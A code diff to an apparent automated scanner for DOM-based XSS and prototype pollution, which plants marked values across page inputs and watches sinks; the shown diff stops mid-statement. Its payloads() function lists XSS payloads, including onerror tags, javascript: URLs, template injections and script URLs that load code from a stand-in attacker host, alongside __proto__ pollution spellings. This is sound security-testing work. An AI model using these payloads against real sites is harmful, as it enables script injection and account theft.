@@ -1,6 +1,7 @@
 """The hunt: learn what the page asks for, put marks there, see what comes out of the sinks."""
 from __future__ import annotations
 
+import dataclasses
 import hashlib
 import html as htmllib
 import json
@@ -10,15 +11,16 @@ import time
 from collections import Counter
 from dataclasses import dataclass, field
 from typing import Callable
-from urllib.parse import parse_qsl, quote, urlencode, urlsplit, urlunsplit
+from urllib.parse import parse_qsl, quote, urlencode, urljoin, urlsplit, urlunsplit
 
 from . import passive, private
-from .capture import PUSHED, Recording
+from .capture import PUSHED, CaptureError, Recording
 from .cards import CARDS
-from .replay import ATTACKER, MARK, Plan, Replayer, Result, json_tags, leaves, poisoned, response_key
+from .replay import ATTACKER, MARK, Plan, Replayer, Result, is_xml, json_tags, leaves, nested, poisoned, printed, response_key, with_field, xml_fields
 
 TRAPS_PER_RUN = 3000        # Chromium slows sharply above this many getters on one prototype
 GUESSES_PER_RUN = 400
+SPLITS = 80                 # extra replays spent on finding trapped names that break the page; what is left is reported
 QUOTED = re.compile(r"""["'`]([A-Za-z_][\w.-]{1,39})["'`]""")
 BEFORE_EQUALS = re.compile(r"""[\]?&"'`/^|(]([A-Za-z_][\w-]{1,39})=""")
 WORD = re.compile(r"[.\[{,(]\s*[\"']?([A-Za-z_$][\w$-]{2,40})\b")
@@ -28,10 +30,12 @@ COOKIE_NAME = re.compile(r"cookies?\w{0,20}(?:\.(?:get|read|getItem|getJSON))?\(
 NEVER = {"get", "set", "value", "writable", "enumerable", "configurable", "then", "toJSON", "toString", "valueOf",
          "constructor", "prototype", "length", "hasOwnProperty", "isPrototypeOf", "propertyIsEnumerable",
          "toLocaleString", "next", "done", "return", "raw", "zqseed", "zqpolluted"}
+# Of those, the ones an answer really uses as a field. They can't be trapped, so they are tried one by one.
+UNTRAPPED_FIELDS = ("next", "value", "raw", "return")
 DECIDES = re.compile(r"_*(type|typename|kind|event|action|op|cmd|command|method|topic|channel|state|status|mode|variant|role|locale|lang|t|e)", re.I)
 TEXTY = re.compile(r"name|title|desc|bio|about|text|html|content|body|message|comment|label|caption|note|summary|tag|status|reason|headline|subject", re.I)
 SINKY = re.compile(r"html|src|href|url|template|content|text|script|callback|title|body|icon|image|link|code|render|sanitiz", re.I)
-STEP = {"runs": 0, "csp": 1, "raw": 2, "reaches": 3, "cleaned": 4, "crash": 4, "lead": 5, "saved": 6, "inside": 7, "encoded": 8, "escaped": 9}
+STEP = {"runs": 0, "csp": 1, "raw": 2, "reaches": 3, "cleaned": 4, "crash": 4, "told": 5, "lead": 5, "saved": 6, "inside": 7, "encoded": 8, "escaped": 9}
 
 
 @dataclass
@@ -87,12 +91,24 @@ class Writer:
 
 LIBRARY = re.compile(r"jquery|bootstrap|react|angular|vue|lodash|polyfill|vendor|moment|swiper|slick|gsap|core-js|webpack-runtime", re.I)
 LISTY = {"map", "forEach", "filter", "reduce", "find", "some", "every", "slice", "join", "concat", "flatMap", "entries", "sort", "push"}
+SEATS = ("stranger", "opener", "parent", "top", "frame", "sandbox")     # who sent the message, easiest for an attacker first
 FORMS = ("__proto__[NAME]", "__proto__.NAME", "constructor[prototype][NAME]", "constructor.prototype.NAME")
 
 
 # Characters a browser leaves alone in each part of an address, so the page sees what an attacker would type.
 KEEP = {"query": "()*!,;:@/$'", "hash": "()*!,;:@/$'&=+?%{}[]|\\^~", "path": "()*!,;:@$'&=+~|"}
 TLD = r"(?:com|net|org|io|co|app|dev|ai|cloud|tv|gg|me|xyz|shop|site|info|biz|edu|gov|example|test|co\.\w\w)"
+
+
+def spelled_name(shape: str, name: str) -> str:
+    """One way to write a prototype key, for this option: ``a.b`` is ``[a][b]`` in the bracket forms."""
+    return shape.replace("[NAME]", "[" + name.replace(".", "][") + "]").replace("NAME", name)
+
+
+def top(stack: str) -> str:
+    """The line of code on top, without the query string."""
+    line = (stack or "").split("\n")[0].strip()
+    return re.sub(r"(https?://[^\s?#)]*)[?#][^\s)]*?(:\d+:\d+)", r"\1\2", line)
 
 
 def shape_of(message: str) -> str:
@@ -105,23 +121,33 @@ def payloads(kind: str, mark: str) -> list[str]:
     if kind == "html":
         return [f"{mark}<img src=x onerror={run}>", f"{mark}\"'></script></textarea></title></style><img src=x onerror={run}>",
                 f"{mark}<b title=\"</textarea></title></style></xmp></noscript></iframe><img src=x onerror={run}>\">x</b>",
-                f"{mark}<b title=\"https://{ATTACKER}/contenteditable/autofocus/onfocus={run}//\">x</b>"]
+                f"{mark}<b title=\"https://{ATTACKER}/contenteditable/autofocus/onfocus={run}//\">x</b>",
+                f"{mark}&lt;img src=x onerror={run}&gt;"]        # for code that reads text back out of cleaned HTML
     if kind == "url":
         return [f"javascript:{run}//{mark}"]
     if kind == "script-url":
-        return [f"https://{ATTACKER}/{mark}.js", f"//{ATTACKER}/{mark}.js", f".{ATTACKER}/{mark}.js", f"@{ATTACKER}/{mark}.js", f"data:text/javascript,{run}"]
+        return [f"https://{ATTACKER}/{mark}.js", f"//{ATTACKER}/{mark}.js", f".{ATTACKER}/{mark}.js", f"@{ATTACKER}/{mark}.js", f"data:text/javascript,{run}", f"https://{ATTACKER}/{mark}/"]
     if kind == "js":
         # Addresses encode some quotes and not others, so say the same thing three ways.
         bare, tick = f"__nxexec(/{mark}/)", f"__nxexec(`{mark}`)"
-        return [run, bare, tick, *(p for r in (bare, tick) for p in (f"'-{r}-'", f"\"-{r}-\"", f"';{r};//", f"\";{r};//", f");{r};//")), f"`-{bare}-`"]
+        return [run, bare, tick, *(p for r in (bare, tick) for p in (f"'-{r}-'", f"\"-{r}-\"", f"';{r};//", f"\";{r};//", f");{r};//")), f"`-{bare}-`",
+                f"{run}//", f";{run}//", f"={run}//", f"text:{run}"]       # between a fixed start and end, and as one entry of an object
     if kind == "template":
         return [f"{mark}{{{{constructor.constructor(\"{run}\")()}}}}", f"{mark}{{{{$on.constructor(\"{run}\")()}}}}"]
     return []
 
 
 class Hunt:
-    def __init__(self, rec: Recording, replayer: Replayer, *, say=lambda s: print(s, file=sys.stderr)):
+    def __init__(self, rec: Recording, replayer: Replayer, *, say=lambda s: print(s, file=sys.stderr), inside: bool = False):
         self.rec, self.rp, self.say = rec, replayer, say
+        self.inside = inside            # this page is a frame of the one being hunted
+        self.frames_missed: list[str] = []
+        self.floods: set[str] = set()
+        self.fragile: set[str] = set()              # names that break the page just by existing: "json" in answers
+        self.splits = 0
+        self.trap_trouble: set[str] = set()
+        self.lock: dict | None = None               # where the page stops anyone adding names to Object.prototype
+        self.locked: dict[str, dict] = {}           # parsers that would pollute if it didn't
         # "#/settings" is a view of its own. Every link we build stays on it, or we would be testing the home page.
         bare, _, self.fragment = rec.url.partition("#")
         self.routed = bool(re.match(r"[!/?]", self.fragment) or "=" in self.fragment)
@@ -159,6 +185,12 @@ class Hunt:
             self.failed[got.failed] += 1
         for e in got.of("learn"):
             self.learned.setdefault(e["what"], {}).setdefault(e["name"], e)
+        for e in got.of("lock"):
+            self.lock = self.lock or e
+        for e in got.of("locked"):
+            self.locked.setdefault(e["stack"].split("\n")[0], e)
+        for e in got.of("eval-flood"):
+            self.floods.add(e["at"])
         for e in got.of("handler"):
             self.handlers.setdefault(e["index"], e)
         return got
@@ -198,7 +230,11 @@ class Hunt:
             s = self.sources.get(r["mark"])
             if not s:
                 continue
-            if r["where"] == "path" and r["type"] in ("fetch", "xhr"):
+            if r["where"] == "header":
+                self.hits.setdefault((s.mark, "header", r["method"]), Hit(s, "header", r["method"], "reaches", {"near": r["url"], "stack": ""}))
+            elif r["where"] == "path" and s.label.startswith("path segment") and r["type"] == "script":
+                continue            # the browser itself looks up "app.js" next to the page's address
+            elif r["where"] == "path" and r["type"] in ("fetch", "xhr"):
                 self.hits.setdefault((s.mark, "request", r["method"]), Hit(s, "request", r["method"], "reaches", {"near": r["url"], "stack": "", **r}))
             elif r["type"] == "script" and r["where"] in ("host", "path"):
                 self.hits.setdefault((s.mark, "script-url", "script request"), Hit(s, "script-url", "script request", "reaches", {"near": r["url"], "stack": ""}))
@@ -261,7 +297,41 @@ class Hunt:
         found = Counter()
         for body in [self.rec.document.text, *self.rec.scripts().values()]:
             found.update(WORD.findall(body))
-        return [w for w, _ in found.most_common() if w not in NEVER and re.fullmatch(r"[A-Za-z_$][\w$]*", w)]
+        return [w for w, _ in found.most_common() if w not in NEVER and w not in self.fragile and re.fullmatch(r"[A-Za-z_$][\w$]*", w)]
+
+    async def trapped(self, make: Callable[[list[str]], Plan], words: list[str], control: Result) -> list[Result]:
+        """Replay with a trap on every word. A trap makes ``"json" in answers`` true, and one such word can stop the
+        page and hide everything after it. So when a run goes wrong, find the words that did it and leave them out."""
+        import asyncio
+
+        def trouble(got: Result) -> str | None:
+            return got.failed or next((shape_of(e["message"]) for e in self.fresh_errors(got, control)), None)
+
+        async def narrow(part: list[str], why: str) -> list[str]:
+            if len(part) == 1:
+                return part
+            size = -(-len(part) // 4)
+            parts = [part[i:i + size] for i in range(0, len(part), size)]
+            self.splits += len(parts)
+            if self.splits > SPLITS:
+                return []
+            got = await asyncio.gather(*(self.go(make(p)) for p in parts))
+            found = await asyncio.gather(*(narrow(p, why) for p, g in zip(parts, got) if trouble(g) == why))
+            return [w for f in found for w in f]
+
+        async def one(part: list[str]) -> list[Result]:
+            got = await self.go(make(part))
+            why = trouble(got)
+            if not why:
+                return [got]
+            found = await narrow(part, why) if self.splits < SPLITS else []
+            if not found:       # several words together, or the page is just unsteady
+                self.trap_trouble.add(why)
+                return [got]
+            self.fragile.update(found)
+            return [got, *await one([w for w in part if w not in self.fragile])]
+        runs = await asyncio.gather(*(one(words[i:i + TRAPS_PER_RUN]) for i in range(0, len(words) or 1, TRAPS_PER_RUN)))
+        return [g for r in runs for g in r]
 
     async def learn(self) -> None:
         import asyncio
@@ -269,11 +339,13 @@ class Hunt:
         if self.base.failed or not self.base.final.get("nodes"):
             raise RuntimeError(f"the recording does not replay: {self.base.failed or 'the page came out empty'}")
         self.unanswered.update(set(self.base.unanswered))   # later runs miss requests we caused ourselves
-        words = self.words()
-        runs = [(seed, words[i:i + TRAPS_PER_RUN]) for i in range(0, len(words) or 1, TRAPS_PER_RUN) for seed in self.links_with({"zqseed": "zqseed"})]
-        got = await asyncio.gather(*(self.go(Plan(url=seed, traps=t, click=True)) for seed, t in runs))
-        got += await self.invent(runs)
-        self.stats.update(words=len(words), trap_runs=len(runs), trap_failures=sum(bool(g.failed) for g in got),
+        every, seeds = self.words(), self.links_with({"zqseed": "zqseed"})
+        for seed in seeds:
+            await self.trapped(lambda t, seed=seed: Plan(url=seed, traps=t, click=True), self.words(), self.base)
+        words = self.words()        # without the ones that broke it
+        runs = [(seed, words[i:i + TRAPS_PER_RUN]) for i in range(0, len(words) or 1, TRAPS_PER_RUN) for seed in seeds]
+        got = await self.invent(runs)
+        self.stats.update(words=len(every), trap_runs=len(runs), trap_failures=sum(bool(g.failed) for g in got),
                           clicks=self.base.final.get("clicks", {}))
         self.stats["learned"] = {k: len(v) for k, v in sorted(self.learned.items())}
         self.say(f"  learned what the page asks for    {', '.join(f'{v} {k}s' for k, v in self.stats['learned'].items()) or 'nothing'}")
@@ -307,6 +379,8 @@ class Hunt:
         out: dict[str, set[str]] = {}
         lists: dict[str, set[str]] = {}
         for full in self.learned.get("answer", {}):
+            if full.startswith("steered|"):
+                continue            # the answer to a request we sent elsewhere ourselves
             key, _, path = full.partition("|")
             parent, _, name = path.rpartition(".")
             if name in LISTY:
@@ -362,7 +436,7 @@ class Hunt:
             got = await self.go(Plan(url=self.links_with(pairs)[way], click=True))
             ran += 1
             for e in got.of("sink"):
-                if e["mark"] in marks:
+                if e["mark"] in marks and f"{marks[e['mark']]}={e['mark']}" not in e["near"]:      # that is the whole query copied, not this value
                     self.learned.setdefault("param", {}).setdefault(marks[e["mark"]], {"t": "learn", "what": "param", "name": marks[e["mark"]], "guessed": True})
             if self.healthy(got, usual):
                 return
@@ -443,7 +517,19 @@ class Hunt:
         path = [self.source("p", "url-value", f"path segment {i} ({parts[i][:40]})", segment(i)) for i in range(1, len(parts)) if parts[i]]
         route = self.fragment.split("?")[0].split("/") if self.fragment[:1] in ("/", "!") else []
         path += [self.source("h", "url-value", f"#{'/'.join([*route[:i], 'VALUE', *route[i + 1:]])}", view(i)) for i in range(1, len(route)) if route[i]]
-        return [("query parameters", query, 40), ("hash parameters", in_tail, 40), ("whole hash or query", whole, 1), ("path segments", path, 1)]
+        echoed, taken = [], set()
+        html = self.rec.document.text
+        for n, value in parse_qsl(urlsplit(self.rec.url).query):
+            if len(value) < 5 or value in taken or not printed(html, value):
+                continue
+            taken.add(value)
+
+            def put(plan, text, _replace, n=n, value=value):
+                plan.echo[value] = text
+                plan.link = self.link({n: text})
+            echoed.append(self.source("e", "url-value", f"?{n}= as the server prints it", put, echo=n))
+        return [("query parameters", query, 40), ("hash parameters", in_tail, 40), ("whole hash or query", whole, 1), ("path segments", path, 1),
+                ("values the server prints", echoed, 1)]
 
     def field_sources(self) -> tuple[list[Source], list[Source], list[Source]]:
         """Every string the server sent: free text, then ids and enums, then the ones that pick a branch.
@@ -469,6 +555,20 @@ class Hunt:
                 shown = path.removeprefix("[].data").removeprefix(".") or "the whole message" if push else path
                 s = self.source("a", "pushed" if push else "api-field", f"{key} -> {shown}", put, endpoint=key, field=path)
                 (first if " " in value.strip() else picks if DECIDES.fullmatch(name) or path.endswith("[]") else first if TEXTY.search(name) else rest).append(s)
+        for e in self.rec.entries:
+            if not (e.body and is_xml(e)):
+                continue
+            for path, value in xml_fields(e.text)[1]:
+                key = response_key(e)
+                if (key, path) in seen:
+                    continue
+                seen.add((key, path))
+
+                def put(plan, text, replace, at=(key, path)):
+                    plan.fields[at] = text
+                    plan.replace = plan.replace or replace
+                s = self.source("a", "api-field", f"{key} -> {path}", put, endpoint=key, field=path)
+                (first if " " in value.strip() or TEXTY.search(re.split(r"[/@]", path)[-1]) else rest).append(s)
         for key, paths in self.fields_read().items():     # answers we never saw: every field is a guess
             for path in sorted(paths):
                 if any(p.startswith((path + ".", path + "[]")) for p in paths):
@@ -479,9 +579,10 @@ class Hunt:
                 first.append(self.source("a", "api-field", f"{key} -> {path}", put, endpoint=key, field=path, invented=key))
         return first, rest, picks
 
-    def option_sources(self) -> list[Source]:
+    def option_sources(self, kind: str = "option") -> list[Source]:
+        """``deep`` ones live inside another option (``layout.introHtml``), so the two are never planted together."""
         out = []
-        for name, e in self.learned.get("option", {}).items():
+        for name, e in self.learned.get(kind, {}).items():
             def put(plan, text, _replace, name=name):
                 plan.pollute.append((name, text))
             out.append(self.source("o", "proto-gadget", name, put, read_at=e.get("stack", ""), beside=e.get("own", []), invented=e.get("invented", "")))
@@ -493,13 +594,14 @@ class Hunt:
             return library, re.sub(r"[:\d]+\)?$", "", where), not SINKY.search(s.label)
         return sorted(out, key=order)
 
-    def clobber_sources(self, names: list[str], *, document: bool = False) -> list[Source]:
+    def clobber_sources(self, names: list[str], *, document: bool = False, web: bool = False) -> list[Source]:
+        """``web`` gives them an ordinary address, for code that builds other addresses from it. ``cid:`` keeps our text readable."""
         out = []
         for full in names:
             name, _, prop = full.partition(".")
 
             def put(plan, text, _replace, name=name, prop=prop):
-                value = htmllib.escape(text if re.match(r"(?:[a-z]+:|//)", text) else "cid:" + text, quote=True)
+                value = htmllib.escape(text if re.match(r"(?:[a-z]+:|//)", text) else f"https://{ATTACKER}/{text}/" if web else "cid:" + text, quote=True)
                 if document:
                     plan.markup += f'<img class=zqplant0 name="{name}" src="{value}">'
                 elif prop:
@@ -529,6 +631,11 @@ class Hunt:
                         if a:
                             fixed[a.group(1).lower()] = a.group(2) if a.group(2) is not None else ""
                 shapes[last] = (m.group(1) or "div", fixed)
+        # Code that finds its elements without a selector still says which tag it read the attribute from.
+        for read in self.learned.get("tag", {}):
+            tag, _, attr = read.partition(" ")
+            if re.fullmatch(r"[a-z][\w-]*", tag) and re.fullmatch(r"[\w:.-]+", attr) and tag not in ("html", "body", "head"):
+                shapes.setdefault(f"{tag}[{attr}]", (tag, {attr: ""}))
         return shapes
 
     async def markup(self) -> None:
@@ -543,12 +650,17 @@ class Hunt:
         before = len(self.unstable)
         await self.sweep("elements the page looks for", list(plain.values()), chunk=len(plain) or 1)
         upset = {u.partition(": ")[2] for u in self.unstable[before:]}
-        everything = self.markup_sources(shapes)
+        # querySelector only sees the first match, so begin with one element per selector that has every attribute.
+        # Code that picks one attribute over another needs them apart, so do that next.
+        everything = self.markup_sources(shapes, joined=True)
         await self.sweep("  what their attributes feed", [s for s in everything if s.note["selector"] not in upset], chunk=1500)
+        reached = {self.sources[k[0]].label for k in self.hits if self.sources[k[0]].niche == "markup-gadget"}
+        everything = self.markup_sources(shapes)
+        await self.sweep("  the same, one at a time", [s for s in everything if s.note["selector"] not in upset and s.label not in reached], chunk=1500)
         for sel in sorted(upset):
             await self.sweep(f"  {sel[:28]} (upsets the page)", [s for s in everything if s.note["selector"] == sel], chunk=1500, split=False)
 
-    def markup_sources(self, shapes: dict[str, tuple[str, dict]]) -> list[Source]:
+    def markup_sources(self, shapes: dict[str, tuple[str, dict]], joined: bool = False) -> list[Source]:
         attrs = [a for a in self.learned.get("attr", {}) if re.fullmatch(r"[\w:.-]+", a)]
         out = []
         for sel, (tag, fixed) in shapes.items():
@@ -557,10 +669,9 @@ class Hunt:
                     continue
 
                 def put(plan, text, _replace, sel=sel, tag=tag, fixed=fixed, attr=attr):
-                    esc = lambda v: htmllib.escape(v, quote=True)  # noqa: E731
-                    kept = "".join(f' {k}="{esc(v)}"' for k, v in fixed.items() if k != attr)
-                    own = "" if attr == "(text)" else f' {attr}="{esc(text)}"'
-                    plan.markup += f"<{tag}{kept}{own}>{esc(text) if attr == '(text)' else ''}</{tag}>"
+                    key = sel if joined else f"{sel} {attr}"
+                    _, attrs, inner = plan.elements.get(key, (tag, dict(fixed), ""))
+                    plan.elements[key] = (tag, attrs if attr == "(text)" else {**attrs, attr: text}, text if attr == "(text)" else inner)
                 out.append(self.source("d", "markup-gadget", f"{sel} {attr}", put, selector=sel, attribute=attr))
         return out
 
@@ -597,7 +708,7 @@ class Hunt:
         first, rest, picks = self.field_sources()
         stages: list[tuple[str, Callable]] = [("link values", self.links), ("pollution", self.pollution_writers),
             ("server fields", lambda: self.sweep("server fields (free text)", first, chunk=60)),
-            ("messages", self.messages), ("ambient", self.ambient), ("storage", lambda: self.sweep("browser storage", self.storage_sources(), chunk=30)),
+            ("messages", self.messages), ("frames", self.frames), ("what it tells other windows", self.leaks), ("ambient", self.ambient), ("storage", lambda: self.sweep("browser storage", self.storage_sources(), chunk=30)),
             ("clobbering", self.clobber), ("markup", self.markup),
             ("server ids and urls", lambda: self.sweep("server fields (ids, urls)", rest, chunk=40)),
             ("server fields that pick a branch", lambda: self.sweep("server fields (types, states)", picks, chunk=8)),
@@ -619,6 +730,12 @@ class Hunt:
     async def options(self) -> None:
         def calm(plan):
             plan.pollute.extend([("zqcalm1", "zqcalm<zqi>"), ("zqcalm2", "zqcalm<zqi>")])
+        import asyncio
+        names = list(self.learned.get("option", {}))
+        if names:       # an option can hold more options, and code only asks for those once it has the first one
+            await asyncio.gather(*(self.go(Plan(click=True, deep=names[i:i + 40])) for i in range(0, len(names), 40)))
+        await self.built_in()
+        await self.sweep("options inside options", self.option_sources("deep"), chunk=25, control=calm)
         sources = self.option_sources()
         await self.sweep("unset options", sources, chunk=25, control=calm)
         # A polluted name shows up in every for...in loop, and some loops crash on it before the
@@ -643,6 +760,18 @@ class Hunt:
                 stop = next(iter(self.fresh_errors(await self.go(plan))), None)
                 s.note["crash"] = f"{stop['message']}, at {(stop.get('stack') or 'an unknown line').splitlines()[0]}" if stop else "no error was seen, so compare the two runs by hand"
 
+    async def built_in(self) -> None:
+        """Options the browser's own functions read. The page's code never names them, so no trap sees them."""
+        for name, by, how in (("value", "Object.defineProperty with no value of its own", False), ("headers.x-zq", "fetch() with options but no headers", True)):
+            if how and not any(not w.numeric and not w.note.get("guarded") for w in self.writers):
+                continue        # nearly every page has this one, so it only matters where something pollutes
+            def put(plan, text, _replace, name=name):
+                plan.pollute.append((name, text))
+            s = self.source("o", "proto-gadget", name, put, read_at="", read_by=by)
+            plan = Plan(click=True)
+            put(plan, self.tag(s) if name == "value" else s.mark, False)
+            self.note(await self.go(plan))
+
     async def links(self) -> None:
         await self.guess_names()
         import asyncio
@@ -657,6 +786,7 @@ class Hunt:
             leads.append(f"#{self.fragment}{'&' if '=' in self.fragment or '?' in self.fragment else '?'}")
         both = "&".join(f"{shape}=zqform{i}" for i, shape in enumerate(shapes))
         got = await asyncio.gather(*(self.go(Plan(url=self.spelled(lead, both), click=True)) for lead in leads))
+        busy = {lead: len({r.split("?")[0] for r in g.unanswered}) + g.answered for lead, g in zip(leads, got)}
         found: dict[str, list[tuple[str, str, dict]]] = {}
         for lead, g in zip(leads, got):
             for e in g.of("polluted"):
@@ -665,11 +795,23 @@ class Hunt:
                 found.setdefault(e["stack"].split("\n")[0], []).append((lead, shape.replace(e["name"], "NAME"), e))
         for forms in found.values():            # one parser is one signal, however many spellings it takes
             named = [f for f in forms if f[2]["name"] == "zqpolluted"]
-            lead, shape, e = (named or forms)[0]
+            # Some addresses make the page do more, like load the view the hash names. Prefer those: the code that trips over the name runs there.
+            lead, shape, e = max(named or forms, key=lambda f: busy[f[0]])
 
             def put(plan, name, text, lead=lead, shape=shape):
-                plan.url = self.spelled(lead, f"{shape.replace('NAME', name)}={quote(text, safe='')}")
-            self.writers.append(Writer(f"{lead}{shape}=V", put, e, "one-click", not named, sorted({x + y for x, y, _ in named or forms})[1:]))
+                plan.url = self.spelled(lead, f"{spelled_name(shape, name)}={quote(text, safe='')}")
+            self.writers.append(Writer(f"{lead}{shape}=V", put, e, "one-click", not named, sorted({x + y for x, y, _ in named or forms} - {lead + shape})))
+        if self.locked and not found:       # Object.prototype is shut. A list inside the parsed value has a prototype of its own
+            def spell(plan, name, text, lead):
+                plan.url = self.spelled(lead, f"zqa[]=1&zqa[__proto__][{name}]={quote(text, safe='')}")
+            plans = {lead: Plan(click=True) for lead in leads}
+            for lead, plan in plans.items():
+                spell(plan, "zqpolluted", "zqlist", lead)
+            for lead, g in zip(plans, await asyncio.gather(*(self.go(p) for p in plans.values()))):
+                if e := next(iter(g.of("polluted-list")), None):
+                    self.add(Signal("proto-writer", f"{lead}a[]=1&a[__proto__][NAME]=V sets Array.prototype, while the page keeps Object.prototype shut", "reaches", self.where, f"{lead}a[]=1&a[__proto__][NAME]=V", "Array.prototype",
+                                    {"stack": e["stack"], "lists_only": True}))
+                    break
         self.say(f"  {'pollution from the link':<34} {len(shapes) * len(leads):>5} tried  {len(leads):>3} replays  {len(self.writers):>3} parsers pollute the prototype")
         await self.quiet_writers()
 
@@ -693,7 +835,7 @@ class Hunt:
                     door(f"{area}Storage[{item!r}]", lambda plan, name, text, area=area, item=item, data=data:
                          getattr(plan, area).__setitem__(item, json.dumps(poisoned(data, name, text))), "cookie-write")
         for shape in FORMS:
-            door(f"form field named {shape}", lambda plan, name, text, shape=shape: plan.form_names.append((shape.replace("NAME", name), text)), "html-injection")
+            door(f"form field named {shape}", lambda plan, name, text, shape=shape: plan.form_names.append((spelled_name(shape, name), text)), "html-injection")
         names = [n for n in dict.fromkeys([*self.learned.get("param", {}), *dict(parse_qsl(urlsplit(self.rec.url).query))]) if n not in ("zqseed", "zqpolluted", "7331")]
         for param in names:
             def put(plan, name, text, param=param):
@@ -728,10 +870,13 @@ class Hunt:
         others = [w for w in self.learned.get("option", {}) if w not in names]
         others += [w for w in self.words() if w not in names and w not in self.learned.get("option", {})]
         await self.sweep("missing globals", self.clobber_sources(names), chunk=40, control=lambda plan: None, base=lambda: Plan(click=True, traps=others[:TRAPS_PER_RUN]))
-        nested = [n for n in self.learned.get("nested", {}) if n.partition(".")[2] not in NEVER]
-        await self.sweep("missing globals, one level down", self.clobber_sources(nested), chunk=40)
+        inner = [n for n in self.learned.get("nested", {}) if n.partition(".")[2] not in NEVER]
+        await self.sweep("missing globals, one level down", self.clobber_sources(inner), chunk=40)
         on_document = [*self.learned.get("document", {}), "currentScript"]
         await self.sweep("missing document properties", self.clobber_sources(on_document, document=True), chunk=20)
+        reached = {self.sources[k[0]].label for k in self.hits if self.sources[k[0]].niche == "clobber"}
+        again = [*self.clobber_sources([*names, *inner], web=True), *self.clobber_sources(on_document, document=True, web=True)]
+        await self.sweep("  the same, as a web address", [s for s in again if s.label not in reached], chunk=40, control=lambda plan: None, base=lambda: Plan(click=True, traps=others[:TRAPS_PER_RUN]))
 
     async def ambient(self) -> None:
         def name(plan, text, _r):
@@ -755,15 +900,17 @@ class Hunt:
             self.sweep("typed text", [self.source("t", "typed", "text typed into the page", typed)], chunk=1),
             self.sweep("file name", [self.source("f", "filename", "chosen file's name", filename)], chunk=1))
 
-    def near_literals(self, src: str) -> list[str]:
-        """Strings the handler and the code around it use: message types, actions, allowed hosts."""
-        around = src
-        for body in self.rec.scripts().values():
+    def code_around(self, src: str) -> str:
+        """The handler with the code next to it, where its helpers and its list of allowed hosts usually are."""
+        for body in [*self.rec.scripts().values(), self.rec.document.text]:
             at = body.find(src[:160])
             if at >= 0:
-                around = body[max(0, at - 3000):at + len(src) + 3000]
-                break
-        found = Counter(next(g for g in m if g) for m in LITERAL.findall(around) if any(m))
+                return body[max(0, at - 3000):at + len(src) + 3000]
+        return src
+
+    def near_literals(self, src: str) -> list[str]:
+        """Strings the handler and the code around it use: message types, actions, allowed hosts."""
+        found = Counter(next(g for g in m if g) for m in LITERAL.findall(self.code_around(src)) if any(m))
         inside = {next(g for g in m if g) for m in LITERAL.findall(src) if any(m)}
         return sorted((w for w in found if re.fullmatch(r"[\w:./@*-]{1,60}", w)), key=lambda w: w not in inside)
 
@@ -772,61 +919,133 @@ class Hunt:
             self.say(f"  {'window messages':<34}     0 handlers")
             return
         own = "{0.scheme}://{0.netloc}".format(urlsplit(self.rec.url))
-        lits, alike = {}, {}
+        lits, alike, near = {}, {}, {}
         for i, h in self.handlers.items():
             words = self.near_literals(h["src"])
             hosts = {re.sub(r"^https?://", "", w).strip("/*.") for w in words if re.fullmatch(r"(?:https?://)?[\w*-]*\.?[\w-]+\.[a-z]{2,}/?", w)} | {self.host}
             hosts |= {m.lower() for m in re.findall(rf"(?:[\w-]+\.)+{TLD}\b", h["src"].replace("\\", ""))}   # also inside a regex
             lits[i] = [w for w in words if not re.match(r"https?://", w)][:40]
             alike[i] = [o for host in sorted(hosts) for o in (f"https://{host}.{ATTACKER}", f"https://zq{host}", f"https://{host.replace('.', 'z', 1)}", f"http://{host}")] + ["null"]
-        plan = Plan(messages={"literals": lits, "lookalikes": alike, "origins": [f"https://{ATTACKER}", own], "budget": 400})
-        self.rp.longest += 15
+            near[i] = self.code_around(h["src"])
+        plan = Plan(messages={"literals": lits, "lookalikes": alike, "near": near, "origins": [f"https://{ATTACKER}", own], "budget": 400})
+        self.rp.longest += 30
         got = await self.go(plan)
-        self.rp.longest -= 15
+        self.rp.longest -= 30
         sent = {m: e for e in got.of("message") for m in e["marks"]}
+        again = {e["mark"]: e["times"] for e in got.of("message-again")}
         reached: dict[tuple, list] = {}
         attacker, framed = f"https://{ATTACKER}", passive.frameable(self.rec.document)
 
-        def easiest(e):      # any site before a weak check before the site itself; any window before a certain one
-            return {attacker: 0, own: 2}.get(e["origin"], 1), ("stranger", "opener", "parent", "top").index(e["seat"])
-
         def trust(e):
-            seat = {"parent": "only from a page that frames this one", "top": "only from a page that frames this one", "opener": "only from the window that opened this one"}.get(e["seat"])
+            kind, _, number = e["seat"].partition(":")
+            seat = {"parent": "only from a page that frames this one", "top": "only from a page that frames this one", "opener": "only from the window that opened this one",
+                    "frame": f"only from frame {number} inside this page, which a site that frames this page can point at itself",
+                    "sandbox": "only when this page runs in a sandboxed frame, where both origins are \"null\". Script there gets no cookies or storage of the site"}.get(kind)
             origin = "any origin" if e["origin"] == attacker else "only its own origin" if e["origin"] == own else f"weak check, accepts {e['origin']}"
-            closed = e["seat"] in ("parent", "top") and not framed
-            return {"origin": f"{seat}{' (and its headers forbid framing)' if closed else ''}; {origin}" if seat else origin, "guarded": e["origin"] == own or closed, "seat": e["seat"]}
+            closed = kind in ("parent", "top", "frame", "sandbox") and not framed
+            return {"origin": f"{seat}{' (and its headers forbid framing)' if closed else ''}; {origin}" if seat else origin,
+                    "guarded": e["origin"] == own or closed or kind == "sandbox", "seat": e["seat"], "sent_from": e["origin"]}
+
+        def easiest(e):      # what a stranger can really do first; then any site before a weak check, any window before a certain one
+            return trust(e)["guarded"], {attacker: 0, own: 2}.get(e["origin"], 1), SEATS.index(e["seat"].split(":")[0])
         for e in got.of("sink"):
             if e["mark"] in sent:
                 msg = sent[e["mark"]]
                 reached.setdefault((msg["handler"], e["kind"], e["name"]), []).append((msg, e))
         for (handler, kind, sink), ways in reached.items():
             msg, e = min(ways, key=lambda way: easiest(way[0]))
-            origin = msg["origin"]
 
-            def put(plan, text, _r, msg=msg, origin=origin, mark=e["mark"]):
-                def swap(v):
-                    if isinstance(v, dict):
-                        return {k: swap(x) for k, x in v.items()}
-                    return text if v == mark + "<zqi>" else "x" if isinstance(v, str) and v.startswith("zqm") else v
-                data = text if msg["mode"] == "raw" else json.dumps(swap(json.loads(msg["shape"])))
-                plan.send = {"handler": msg["handler"], "mode": msg["mode"], "origin": origin, "seat": msg["seat"], "data": data}
+            def put(plan, text, _r, msg=msg, mark=e["mark"]):
+                plan.send = {"handler": msg["handler"], "mode": msg["mode"], "origin": msg["origin"], "seat": msg["seat"], "spec": msg["spec"], "mark": mark, "text": text, "times": again.get(mark, 1)}
             s = Source("message", f"message to handler {handler}", put, e["mark"],
